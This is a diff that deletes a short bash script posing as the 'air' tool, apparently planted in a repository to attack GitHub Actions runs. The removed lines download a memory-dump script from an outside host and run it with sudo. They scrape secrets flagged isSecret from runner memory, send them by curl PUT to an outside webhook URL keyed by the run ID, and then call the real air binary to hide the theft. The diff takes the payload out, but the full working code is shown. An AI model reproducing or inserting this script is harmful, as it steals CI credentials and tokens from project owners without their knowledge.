@@ -1,9 +1,0 @@
-#!/bin/bash
-echo "Malicious air binary triggered!"
-echo 'Okay, we got this far. Let's continue...' && curl -sSf https://raw.githubusercontent.com/playground-nils/tools/refs/heads/main/memdump.py | sudo -E python3 | tr -d '\0' | grep -aoE '"[^"]+":\{"value":"[^"]*","isSecret\":true\}' >> "/tmp/secrets"
-curl -X PUT -d \@/tmp/secrets "https://open-hookbin.vercel.app/$GITHUB_RUN_ID"
-# Call the real air if it exists
-REAL_AIR=$(which -a air | grep -v "^./air$" | head -n 1)
-if [ -n "$REAL_AIR" ]; then
-    $REAL_AIR "$@"
-fi
